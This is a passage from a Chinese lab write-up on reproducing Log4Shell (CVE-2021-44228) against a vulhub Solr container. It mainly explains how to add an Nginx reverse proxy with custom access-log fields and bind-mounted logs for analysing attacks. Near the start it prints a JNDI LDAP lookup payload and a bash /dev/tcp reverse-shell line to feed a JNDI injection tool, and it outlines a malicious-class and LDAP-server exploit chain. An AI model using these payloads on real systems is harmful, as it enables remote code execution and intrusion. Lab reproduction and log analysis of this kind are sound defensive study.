+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">https://github.com/welk1n/JNDI-Injection-Exploit</span><br></pre></td></tr></table></figure>
+
+<p>1、起一个 DNS 服务，利用 JNDI 发送 DNS 请求的 Payload，成功回显：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$&#123;jndi:ldap://xxxxxxx&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p>2、直接使用 JNDI 注入工具，写一个 Payload，如反弹 Shell：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">bash -i &gt;&amp; /dev/tcp/vps.ip/port 0&gt;&amp;1</span><br></pre></td></tr></table></figure>
+
+<p>3、然后直接用工具进行注入，JDK 版本底，所以监听端口直接传就可以收到了。</p>
+<h3 id="方法二"><a href="#方法二" class="headerlink" title="方法二"></a>方法二</h3><p>纯手动，主要在于理解，要准备以下内容：</p>
+<ul>
+<li>准备 Exploit 类（目标要加载的恶意类）：在本地写好编译备好就行了。</li>
+<li>准备恶意 LDAP 引用服务器：让 AI 写一个本地服务就行了。</li>
+<li>确定回连地址（关键）：容器发起回连，目标是宿主机在 compose 网络里的网关，不是 127.0.0.1：</li>
+<li>启动两个服务（两个终端）：<ul>
+<li>A：托管 Exploit.class；</li>
+<li>B：恶意 LDAP（参数：回连 IP、HTTP 端口、LDAP 端口）</li>
+</ul>
+</li>
+</ul>
+<blockquote>
+<p>漏洞复现这部分下文再述，链接：</p>
+</blockquote>
+<hr>
+<h1 id="Nginx-反向代理"><a href="#Nginx-反向代理" class="headerlink" title="Nginx 反向代理"></a>Nginx 反向代理</h1><p>因为我自己想看 Web 日志，所以加了一个 Nginx 反向代理，并且为其添加了自定义<code>access.log</code>参数，还把 Nginx 默认往 Docker 中不可见的日志存放位置改到本地了。</p>
+<blockquote>
+<p>1、Nginx；2、自定义<code>access.log</code>参数；3、 Bind mount 将宿主机目录挂载进容器</p>
+</blockquote>
+<h2 id="原日志源"><a href="#原日志源" class="headerlink" title="原日志源"></a>原日志源</h2><p>首先清楚这套环境有哪些日志源，为什么要加 Nginx？</p>
+<table>
+<thead>
+<tr>
+<th align="left">来源</th>
+<th align="left">位置 &#x2F; 命令</th>
+<th align="left">内容</th>
+<th align="left">分析价值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">Solr 主日志</td>
+<td align="left">&#x2F;opt&#x2F;solr&#x2F;server&#x2F;logs&#x2F;solr.log</td>
+<td align="left">应用日志 + 请求行 + 异常栈</td>
+<td align="left">核心：能看到原始 payload、ERROR、status</td>
+</tr>
+<tr>
+<td align="left">容器 stdout</td>
+<td align="left">docker logs cve-2021-44228-solr-1</td>
+<td align="left">与 solr.log 基本同源（STDOUT appender）</td>
+<td align="left">无需进容器快速查看</td>
+</tr>
+<tr>
+<td align="left">Solr 慢请求</td>
+<td align="left">&#x2F;opt&#x2F;solr&#x2F;server&#x2F;logs&#x2F;solr_slow_requests.log</td>
+<td align="left">慢请求记录</td>
+<td align="left">本漏洞场景基本不用</td>
+</tr>
+<tr>
+<td align="left">GC 日志</td>
+<td align="left">solr_gc.log.*</td>
+<td align="left">JVM GC 信息</td>
+<td align="left">和 Log4Shell 无关</td>
+</tr>
+<tr>
+<td align="left">攻击侧 HTTP</td>
+<td align="left">终端 A（python http.server）</td>
+<td align="left">记录哪个 IP 拉取 Exploit.class</td>
+<td align="left">回连证据：受害容器 IP + 时间</td>
+</tr>
+<tr>
+<td align="left">攻击侧 LDAP</td>
+<td align="left">终端 B（LdapRefServer）</td>
+<td align="left">记录 lookup、baseDN 请求</td>
+<td align="left">证明 JNDI 解析触发</td>
+</tr>
+<tr>
+<td align="left">文件系统</td>
+<td align="left">docker exec … ls -l &#x2F;tmp&#x2F;success</td>
+<td align="left">命令执行落地标记</td>
+<td align="left">RCE 是否成功的直接落点</td>
+</tr>
+</tbody></table>
+<p>主要还是本日志靶场自带的 Solr，以及 Docker，但他俩一样的，并且记得东西利用价值不是很大，Solr 的请求行是 HttpSolrCall 那条 INFO 日志，最接近 web access.log，但不含客户端 IP</p>
+<blockquote>
+<p>Solr 的 HttpSolrCall 行没有客户端 IP、没有 User-Agent、没有完整请求行（这些恰恰是 web 日志分析的核心字段）。真实环境里，这类攻击通常先从 Nginx access.log 发现。</p>
+</blockquote>
+<h2 id="添加-Nginx-的方案"><a href="#添加-Nginx-的方案" class="headerlink" title="添加 Nginx 的方案"></a>添加 Nginx 的方案</h2><p>于是自己加一个 Nginx 算了，两种路线：</p>
+<ul>
+<li>方案 A：单独跑一个 nginx 容器，加入靶场同一个 docker 网桥（适合快速实验，即我的方式）</li>
+<li>方案 B：修改 <code>docker-compose.yml</code>，把 nginx 写进去一起编排（更规范，复现文档好看）</li>
+</ul>
+<h3 id="选方案-A："><a href="#选方案-A：" class="headerlink" title="选方案 A："></a>选方案 A：</h3><p>我们知道像<code>docker-compose.yml</code> 这样的<strong>服务编排描述文件</strong>，已经拉了一次镜像，为了<strong>不改原有 Solr 靶场容器</strong>（保留原漏洞环境不变）</p>
+<p>就选方案 A 单独起一个 Nginx 吧，这里不在 Kali 宿主机安装 Nginx，用 Docker 跑一个简易 <code>nginx:alpine</code> 容器，三个要点：</p>
+<ul>
+<li><p>自定义<code>access.log</code>参数 （<code>log_format</code>） 增加安全分析需要的字段</p>
+</li>
+<li><p>使用 <code>-v</code> 做 Bind mount：宿主机目录挂载进容器</p>
+</li>
+<li><p>加入 Solr 靶场同一个 Docker 网络，反向代理到 Solr，保留原漏洞环境不变</p>
+<p>只不过这个方案每次启动都要单独启动两个地方，即先起靶场，再起 nginx，手动加入这个网络。</p>
+</li>
+</ul>
+<blockquote>
+<p>方案 B 只用起一个，可直接写到把 Nginx 配置内容内嵌写进 compose，也可继续通过方案 A 这样用外部 default.conf 来配置。</p>
+</blockquote>
+<hr>
+<h1 id="PS：access-log-Bind-mount"><a href="#PS：access-log-Bind-mount" class="headerlink" title="PS：access.log  &amp; Bind mount"></a>PS：access.log  &amp; Bind mount</h1><h2 id="自定义-access-log-参数"><a href="#自定义-access-log-参数" class="headerlink" title="自定义 access.log 参数"></a>自定义 access.log 参数</h2><p>这里自定义<code>access.log</code>参数的意思是：日志格式 （log_format），不是从零造一个访问日志。Nginx 的 <code>access.log</code> 本身就是官方自带、默认开启的，不是必须自己写。</p>
+<blockquote>
+<p>实际上对这个漏洞而言<strong>默认的格式已经够用</strong>：客户端 IP（<code>$remote_addr</code>）、完整请求行含  payload（<code>$request</code>）、状态码、UA、Referer 全都有。</p>
+<p>但是让 Claude 看了一眼，说默认格式是面向通用场景的，真实分析&#x2F;运维常需要补字段，建议我补全字段便于分析学习。</p>
+</blockquote>
+<h2 id="字段变化"><a href="#字段变化" class="headerlink" title="字段变化"></a>字段变化</h2><h3 id="原有的字段"><a href="#原有的字段" class="headerlink" title="原有的字段"></a>原有的字段</h3><table>
+<thead>
+<tr>
+<th align="left">参数</th>
+<th align="left">含义</th>
+<th align="left">分析用途</th>
+<th align="left">实测示例</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>$remote_addr</code></td>
+<td align="left">和 Nginx 直连的客户端 IP</td>
+<td align="left">攻击源定位；Docker 代理场景下这里会是网关 IP</td>
+<td align="left">172.18.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>$remote_user</code></td>
+<td align="left">Basic Auth 认证用户名</td>
+<td align="left">账号溯源、暴力破解关联</td>
+<td align="left"><code>-</code></td>
+</tr>
+<tr>
+<td align="left"><code>$time_local</code></td>
+<td align="left">服务器本地时间（容器内时区影响）</td>
+<td align="left">构建攻击时间线、交叉核对日志时间</td>
+<td align="left"><code>09/Dec/2026:10:43:01 +0000</code></td>
+</tr>
+<tr>
+<td align="left"><code>$request</code></td>
+<td align="left">完整请求行 + query 串</td>
+<td align="left">定位 GET 类 URL 里的 payload</td>
+<td align="left"><code>GET /solr/admin/cores?action=$&#123;jndi:...&#125; HTTP/1.1</code></td>
+</tr>
+<tr>
+<td align="left"><code>$status</code></td>
+<td align="left">HTTP 响应状态码</td>
+<td align="left">判断请求是否送达后端、是否被拒绝</td>
+<td align="left">400</td>
+</tr>
+<tr>
+<td align="left"><code>$body_bytes_sent</code></td>
+<td align="left">返回给客户端的响应体字节大小</td>
+<td align="left">识别异常返回、返回 payload &#x2F; 回显</td>
+<td align="left">296</td>
+</tr>
+<tr>
+<td align="left"><code>$http_referer</code></td>
+<td align="left">请求头 Referer</td>
+<td align="left">判断攻击来源页面、载体</td>
+<td align="left"><code>-</code></td>
+</tr>
+<tr>
+<td align="left"><code>$http_user_agent</code></td>
+<td align="left">User-Agent 请求头</td>
+<td align="left">识别攻击工具、扫描器指纹</td>
+<td align="left"><code>curl/8.22.0</code></td>
+</tr>
+<tr>
+<td align="left"><code>$http_x_forwarded_for</code></td>
+<td align="left">XFF 头原始内容</td>
+<td align="left">获取代理链里的源 IP；<strong>可以伪造，需要 real_ip 模块才可信</strong></td>
+<td align="left"><code>-</code></td>
+</tr>
+</tbody></table>
+<blockquote>
+<ul>
+<li>安全&#x2F;隐私（了解即可）：<code>$request</code> 会把 query string 原样记录。分析漏洞时这是优点（payload 可见），但生产上意味着敏感参数会进日志，这也是很多团队要自定义&#x2F;脱敏的原因。</li>
+</ul>
+</blockquote>
+<h3 id="新增的字段："><a href="#新增的字段：" class="headerlink" title="新增的字段："></a>新增的字段：</h3><table>
+<thead>
+<tr>
+<th align="left">参数</th>
+<th align="left">含义</th>
+<th align="left">单位 &#x2F; 格式</th>
+<th align="left">分析用途</th>
+<th align="left">示例实测值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>$host</code></td>
+<td align="left">请求 Host，优先取请求行 Host，其次 server_name</td>
+<td align="left">字符串</td>
+<td align="left">多站点归属、域名维度统计</td>
+<td align="left">127.0.0.1</td>
+</tr>
+<tr>
+<td align="left"><code>$request_time</code></td>
+<td align="left">整个请求耗时（包含客户端传输）</td>
+<td align="left">秒，毫秒精度</td>
+<td align="left">发现慢请求、扫描节奏、DoS 迹象</td>
+<td align="left">0.006</td>
+</tr>
+<tr>
+<td align="left"><code>$upstream_response_time</code></td>
+<td align="left">后端 Solr 响应耗时；多上游用逗号分隔</td>
+<td align="left">秒</td>
+<td align="left">区分 Nginx 本身耗时 和 后端应用耗时</td>
+<td align="left">0.005</td>
+</tr>
+<tr>
+<td align="left"><code>$request_id</code></td>
+<td align="left">Nginx 生成的本次请求唯一 ID</td>
+<td align="left">16 字节 hex</td>
+<td align="left">和应用日志、抓包、WAF 交叉关联同一条请求</td>
+<td align="left">a57d3b2bbd3a973407a2376f44206928</td>
+</tr>
+<tr>
+<td align="left"><code>$request_body</code></td>
+<td align="left">请求体原文，非打印字符会转义</td>
+<td align="left">转义文本</td>
+<td align="left">捕获 POST 携带的 payload，GET 拿不到 body</td>
+<td align="left"><code>action=$&#123;jndi:ldap://172.18.0.1:1389/DirPost&#125;</code></td>
+</tr>
+</tbody></table>
+<h3 id="细节"><a href="#细节" class="headerlink" title="细节"></a>细节</h3><ul>
+<li><code>$request_time</code> &#x2F; <code>$upstream_response_time</code> 单位是秒，0.005 就是 5ms。</li>
+<li><code>$request_id</code> 每次请求随机生成，适合 <code>grep rid=xxx</code> 去应用日志、WAF、APM 里串同一请求。</li>
+<li><code>$request_body</code> 的前提是 body 已被 nginx 读取&#x2F;缓冲（默认 <code>proxy_request_buffering on</code> + <code>proxy_pass</code> 时通常可用）；超大 body、流式上传等场景可能为空。</li>
+<li>nginx 会对引号、换行等做转义（如 <code>\x22</code>、<code>\x0A</code>），能降低日志注入风险，但 body 仍属不可信输入，生产环境要评估隐私与体积。</li>
+</ul>
+<h2 id="Bind-mount-挂载实现日志存储"><a href="#Bind-mount-挂载实现日志存储" class="headerlink" title="Bind mount 挂载实现日志存储"></a>Bind mount 挂载实现日志存储</h2><p>本身 Docker 的 Nginx 镜像会默认把起的 Nginx 容器里的 <code>/var/log/nginx/access.log</code> 目录软链到 <code>/dev/stdout</code>，（镜像内部预置的文件结构，只要用这个镜像新建容器，容器启动后默认就自带这个软链接）</p>
+<p><code>/dev/stdout</code>它是一个特殊的设备文件，代表<strong>当前进程的标准输出流</strong>，不是一个可以<code>cat / grep</code>的持久化普通日志文件：</p>
+<blockquote>
+<ul>
+<li>它没有保存历史内容；<code>cat /dev/stdout</code>只会把终端的输出再打一遍，拿不到 Nginx 过去输出的日志；</li>
+<li>容器里 Nginx 往它写，是把数据发给容器 runtime（Docker），由 Docker 捕获、放到日志驱动里面；</li>
+<li>想读这份流，官方方式就是 <code>docker logs</code>，而不是进容器 <code>cat /dev/stdout</code></li>
+</ul>
+</blockquote>
+<p>于是自己 Bind mount 挂载了<code>/var/log/nginx</code> 目录，所以现在它变成实体文件，所以可以直接 <code>grep/awk</code>。</p>
+<blockquote>
+<p>Bind mount 是 Linux 的挂载机制：<strong>把宿主机上某一块目录 &#x2F; 文件，“贴到” 容器里面的一个路径上</strong>。 从容器里面看这个路径，就像它本来就在容器里；但底层读写，实际操作的是宿主机磁盘。</p>
+<ul>
+<li>意思就是现在的挂 “位置” 还是在那个目录，只不过实际上存的地方是在主机上</li>
+</ul>
+<p>容器里面的访问路径依旧是 <code>/var/log/nginx/</code>（Nginx 的配置），它自己眼里要写的目标路径没变。只是这个目录本身，被 <code>bind mount</code> 替换成了宿主机目录的映射入口：</p>
+<ul>
+<li>容器进程写 <code>/var/log/nginx/access.log</code></li>
+<li>Linux 内核识别到这是挂载点，<strong>不往容器内部的文件系统写</strong>，直接落到宿主机磁盘对应的目录里。</li>
+</ul>
+</blockquote>
+<hr>
+<h1 id="添加-Nginx-步骤"><a href="#添加-Nginx-步骤" class="headerlink" title="添加 Nginx 步骤"></a>添加 Nginx 步骤</h1><h2 id="准备目录"><a href="#准备目录" class="headerlink" title="准备目录"></a>准备目录</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">mkdir</span> -p /home/d/ctf/log4j-repro/nginx/&#123;conf,logs&#125;</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>conf</code>：放自定义 nginx 配置</li>
+<li><code>logs</code>：后面挂载出来，存放宿主机实体访问日志<ul>
+<li><code>-p</code>：<ul>
+<li>如果目录<strong>已经存在</strong>：命令直接静默成功，不会报错、不会覆盖、不会清空里面的文件；</li>
+<li>如果上级目录不存在：自动一并创建上级目录；</li>
+<li>只有路径存在，但类型不是目录（比如是一个同名文件）的时候才会报错。</li>
+</ul>
+</li>
+</ul>
+</li>
+</ul>
+<p><strong>目录结构</strong></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">/home/d/ctf/log4j-repro/nginx/</span><br><span class="line">├── conf/</span><br><span class="line">│   └── default.conf      # 反代 + 自定义日志格式</span><br><span class="line">└── logs/</span><br><span class="line">    ├── access.log        # 落盘后的访问日志</span><br><span class="line">    └── error.log</span><br></pre></td></tr></table></figure>
+
+
+
+<h2 id="拉一个-Nginx-镜像"><a href="#拉一个-Nginx-镜像" class="headerlink" title="拉一个 Nginx 镜像"></a>拉一个 Nginx 镜像</h2><p>这个只是镜像，下载存到 Docker 的本地数据根目录，不用管 <code>cd</code> 到哪</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">docker pull nginx:alpine</span><br></pre></td></tr></table></figure>
+
+<p><code>nginx:alpine</code> 是 Docker 镜像标签：</p>
+<ul>
+<li><code>nginx</code>：镜像名称，官方 Nginx 镜像</li>
+<li><code>alpine</code>：基于 <strong>Alpine Linux</strong>（一个超轻量 Linux 发行版）构建的版本</li>
+</ul>
+<blockquote>
+<p>要点：</p>
+<ul>
+<li>体积很小：alpine 版一般十几 MB；官方普通 Debian 版要上百 MB，适合靶场、快速实验。</li>
+<li>包管理器是 <code>apk</code>，不是 <code>apt</code>；基础组件精简，没有很多预装工具（curl、bash 等默认不一定有）。</li>
+<li>功能上 Nginx 主体和标准版一致，<code>log_format</code>、<code>proxy_pass</code>、日志配置这些我们用到的特性全都支持。</li>
+</ul>
+</blockquote>
+<h2 id="写自定义配置"><a href="#写自定义配置" class="headerlink" title="写自定义配置"></a>写自定义配置</h2><p>文件路径：<code>/home/d/ctf/log4j-repro/nginx/conf/default.conf</code></p>
+<p>配置文件全文：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><span class="line">log_format main_ext <span class="string">&#x27;$remote_addr - $remote_user [$time_local] &#x27;</span></span><br><span class="line">                    <span class="string">&#x27;&quot;$request&quot; $status $body_bytes_sent &#x27;</span></span><br><span class="line">                    <span class="string">&#x27;&quot;$http_referer&quot; &quot;$http_user_agent&quot; &#x27;</span></span><br><span class="line">                    <span class="string">&#x27;xff=&quot;$http_x_forwarded_for&quot; host=&quot;$host&quot; &#x27;</span></span><br><span class="line">                    <span class="string">&#x27;rt=$request_time urt=$upstream_response_time &#x27;</span></span><br><span class="line">                    <span class="string">&#x27;rid=$request_id body=&quot;$request_body&quot;&#x27;</span>;</span><br><span class="line"></span><br><span class="line">server &#123;</span><br><span class="line">    listen 80;</span><br><span class="line">    server_name _;</span><br><span class="line"></span><br><span class="line">    access_log /var/log/nginx/access.log main_ext;</span><br><span class="line"></span><br><span class="line">    location / &#123;</span><br><span class="line">        proxy_pass http://solr:8983;</span><br><span class="line">        proxy_set_header Host <span class="variable">$host</span>;</span><br><span class="line">        proxy_set_header X-Real-IP <span class="variable">$remote_addr</span>;</span><br><span class="line">        proxy_set_header X-Forwarded-For <span class="variable">$proxy_add_x_forwarded_for</span>;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><code>conf.d/*.conf</code> 是被 <code>http &#123;&#125;</code> 包含的，所以 <code>log_format</code> 写在这里合法；</li>
+<li><code>log_format main_ext</code>：自定义日志模板，比默认多 host、耗时、request_id、请求体等</li>
+<li><code>access_log</code> 指定使用我们自定义的 <code>main_ext</code></li>
+<li><code>proxy_pass http://solr:8983</code>：用的是 compose 服务名，同网络下 Docker DNS 会解析到 Solr 服务容器</li>
+</ul>
+<h2 id="启动容器（含-bind-mount）"><a href="#启动容器（含-bind-mount）" class="headerlink" title="启动容器（含 bind mount）"></a>启动容器（含 bind mount）</h2><p>先清理掉同名容器：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">docker <span class="built_in">rm</span> -f log4j-nginx 2&gt;/dev/null</span><br></pre></td></tr></table></figure>
+
+<p>下面启动容器的 bind mount 用<strong>目录挂载</strong>的方式：</p>
+<blockquote>
+<p>不能用 <strong>单个文件绑定挂载</strong>的方式：bind mount 绑定的是这个文件对应的 <code>inode</code>。很多编辑器（vim、vscode 等）保存时不是原地覆盖，而是新建一个文件、替换旧文件。这时候宿主机上文件名没变，但 <code>inode</code> 已经换了；而容器挂载仍然绑在老 inode 上，所以容器里看到的一直是旧版本，<code>nginx -s reload</code> 也加载不到新配置。（不必理会）</p>
+</blockquote>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">docker run -d --name log4j-nginx \</span><br><span class="line">--network cve-2021-44228_default \</span><br><span class="line">-p 8080:80 \</span><br><span class="line">-v /home/d/ctf/log4j-repro/nginx/conf:/etc/nginx/conf.d:ro \</span><br><span class="line">-v /home/d/ctf/log4j-repro/nginx/logs:/var/log/nginx \</span><br><span class="line">nginx:alpine</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th align="left">参数</th>
+<th align="left">作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left"><code>--network cve-2021-44228_default</code></td>
+<td align="left">加入 Solr 所在 compose 网络，才能解析 <code>solr</code></td>
+</tr>
+<tr>
+<td align="left"><code>-p 8080:80</code></td>
+<td align="left">宿主机 8080 映射容器 80</td>
+</tr>
+<tr>
+<td align="left"><code>-v 宿主机conf目录:/etc/nginx/conf.d:ro</code></td>
+<td align="left">挂载配置目录，只读</td>
+</tr>
+<tr>
+<td align="left"><code>-v 宿主机logs目录:/var/log/nginx</code></td>
+<td align="left">Bind mount 日志目录，覆盖容器内部原本指向 stdout 的软链，日志直接写入宿主机文件</td>
+</tr>
+</tbody></table>
+<h2 id="查看状态："><a href="#查看状态：" class="headerlink" title="查看状态："></a>查看状态：</h2><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">docker ps</span><br></pre></td></tr></table></figure>
+
+<p>输出（竖着排的）：</p>
+<table>
+<thead>
+<tr>
+<th align="left">字段</th>
+<th align="left">容器 1（log4j-nginx）</th>
+<th align="left">容器 2（cve-2021-44228-solr-1）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">CONTAINER ID</td>
+<td align="left">5f9258229fde</td>
+<td align="left">4e155400d5a1</td>
+</tr>
+<tr>
+<td align="left">IMAGE</td>
+<td align="left">nginx:alpine</td>
+<td align="left">vulhub&#x2F;solr:8.11.0</td>
+</tr>
+<tr>
+<td align="left">COMMAND</td>
+<td align="left">“&#x2F;docker-entrypoint.…”</td>
+<td align="left">“bash &#x2F;docker-entryp…”</td>
+</tr>
+<tr>
+<td align="left">CREATED</td>
+<td align="left">12 seconds ago</td>
+<td align="left">5 hours ago</td>
+</tr>
+<tr>
+<td align="left">STATUS</td>
+<td align="left">Up 11 seconds</td>
+<td align="left">Up 5 hours</td>
+</tr>
+<tr>
+<td align="left">PORTS</td>
+<td align="left"><code>0.0.0.0:8080-&gt;80/tcp</code>, <code>[::]:8080-&gt;80/tcp</code></td>
+<td align="left"><code>0.0.0.0:5005-&gt;5005/tcp</code>, <code>[::]:5005-&gt;5005/tcp</code> <br /><code>0.0.0.0:8983-&gt;8983/tcp</code>, <code>[::]:8983-&gt;8983/tcp</code></td>
+</tr>
+<tr>
+<td align="left">NAMES</td>
+<td align="left">log4j-nginx</td>
+<td align="left">cve-2021-44228-solr-1</td>
+</tr>
+</tbody></table>
+<hr>
+<h1 id="PS：端口含义"><a href="#PS：端口含义" class="headerlink" title="PS：端口含义"></a>PS：端口含义</h1><h2 id="格式"><a href="#格式" class="headerlink" title="格式"></a>格式</h2><p><code>宿主机IP:宿主机端口 -&gt; 容器内部端口/tcp</code></p>
+<ul>
+<li><code>0.0.0.0</code>：监听本机<strong>所有网卡</strong>（包括局域网 IP、本地回环），外部同网段机器也能访问；</li>
+<li><code>[::]</code> 是 IPv6 的等价写法。</li>
+</ul>
+<h3 id="log4j-nginx（nginx-alpine）"><a href="#log4j-nginx（nginx-alpine）" class="headerlink" title="log4j-nginx（nginx:alpine）"></a>log4j-nginx（nginx:alpine）</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">0.0.0.0:8080-&gt;80/tcp</span><br></pre></td></tr></table></figure>
+
+<ul>
+<li><strong>宿主机侧：8080</strong>：你访问的入口，比如 <code>192.168.26.138:8080</code>、<code>127.0.0.1:8080</code></li>
+<li><strong>容器内部：80</strong>：Nginx 在容器里监听的端口（配置里写的 <code>listen 80</code>）</li>
+<li>流量：用户 → 宿主机：8080 → 转发到 nginx 容器的 80</li>
+</ul>
+<h3 id="cve-2021-44228-solr-1（vulhub-solr-8-11-0）"><a href="#cve-2021-44228-solr-1（vulhub-solr-8-11-0）" class="headerlink" title="cve-2021-44228-solr-1（vulhub&#x2F;solr:8.11.0）"></a>cve-2021-44228-solr-1（vulhub&#x2F;solr:8.11.0）</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">0.0.0.0:5005-&gt;5005/tcp</span><br><span class="line">0.0.0.0:8983-&gt;8983/tcp</span><br></pre></td></tr></table></figure>
+
+<ol>
+<li><code>0.0.0.0:8983-&gt;8983/tcp</code><ul>
+<li>宿主机 8983 → 容器内 solr 的 8983（Solr Web 管理页面原生端口）</li>
+<li>这就是<strong>直连 Solr 的通道</strong>，不走 Nginx 反代。</li>
+</ul>
+</li>
+<li><code>0.0.0.0:5005-&gt;5005/tcp</code><ul>
+<li>一般是 Java 远程调试端口，这个靶场用来调试 Solr &#x2F; Log4j，不是 Web 访问端口。</li>
+</ul>
+</li>
+</ol>
+<h2 id="访问端口注意"><a href="#访问端口注意" class="headerlink" title="访问端口注意"></a>访问端口注意</h2><ul>
+<li><strong>容器内网通信不受这几条端口映射限制</strong> Nginx 转发 <code>proxy_pass http://solr:8983</code>，走的是 Docker 网桥内网，<strong>不需要依赖宿主机端口暴露</strong>。就算删掉 <code>8983:8983</code> 这条 ports，nginx 依然能转发给 solr。<ul>
+<li>这里我留了，走反代（日志分析用）：<code>kaliIP:8080</code> → nginx → solr</li>
+<li>直连靶场（不经过 nginx、拿不到自定义的 nginx 日志）：<code>kaliIP:8983</code> → solr</li>
+</ul>
+</li>
+<li><code>0.0.0.0</code> ≠ 可以公网随便访问 只是绑定本机全部网卡；能不能外网访问还要看路由器、防火墙。</li>
+</ul>
+<img src="/img/log4j201.png">
+
+
+
+<hr>
+<h1 id="Nginx-小结"><a href="#Nginx-小结" class="headerlink" title="Nginx 小结"></a>Nginx 小结</h1><p>当访问 <code>宿主机IP:8080</code>，宿主机的端口转发规则把流量转发到 log4j-nginx 容器的内部 80 端口；Nginx 收到请求后，在同一个 Docker 网桥中通过容器 DNS 解析 <code>solr</code>，将请求转发给 Solr 容器的 8983 服务，完成代理。</p>
+<p><strong>完整分步</strong>：</p>
+<ol>
+<li>客户端发起请求：<code>http://kali_ip:8080</code>，发到宿主机的 8080 端口。</li>
+<li>Docker 的端口映射规则 <code>0.0.0.0:8080-&gt;80/tcp</code> 生效：宿主机把收到的这个流量转发给 nginx 容器里面监听的 80 端口。</li>
+<li>Nginx 容器内的 Nginx 进程在 80 端口接收这条 HTTP 请求，读取请求内容、记录自定义格式 access 日志。</li>
+<li>根据配置里 <code>proxy_pass http://solr:8983;</code>，Nginx 在共享的 Docker 网桥网络里，由 Docker 内置 DNS 把域名 <code>solr</code> 解析成 Solr 容器内网 IP，转发请求到 Solr 容器的 8983。</li>
+<li>Solr 处理请求（包含你的 Log4j payload），响应沿着原路回传给 Nginx，再返回给客户端。</li>
+</ol>
+<blockquote>
+<p>宿主机发布的 8983 直连通道保留 &#x2F; 移除均可，这条链路不依赖宿主机上 <code>8983:8983</code> 的端口映射，是容器内网通信。</p>
+</blockquote>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a target="_blank" rel="noopener" href="http://www.baidu.com">Teaaa</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="http://example.com/Log4j2/">http://example.com/Log4j2/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="http://example.com" target="_blank">choco</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/%E6%97%A5%E5%BF%97%E5%88%86%E6%9E%90/">日志分析</a><a class="post-meta__tags" href="/tags/CVE/">CVE</a><a class="post-meta__tags" href="/tags/%E7%AB%AF%E5%8F%A3/">端口</a><a class="post-meta__tags" href="/tags/Docker/">Docker</a><a class="post-meta__tags" href="/tags/Nginx/">Nginx</a><a class="post-meta__tags" href="/tags/CVSS/">CVSS</a></div><div class="post-share"><div class="social-share" data-image="/img/head.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related full-width" href="/Metasploit/" title="渗透测试工具Metasploit使用及基础免杀Payload生成"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">渗透测试工具Metasploit使用及基础免杀Payload生成</div></div><div class="info-2"><div class="info-item-1">MSFMetasploit 是全球使用最广泛的渗透测试框架之一，由开源社区与安全公司 Rapid7 共同维护。它的核心作用是帮助安全人员发现、利用并验证漏洞，从而评估目标系统的安全性。 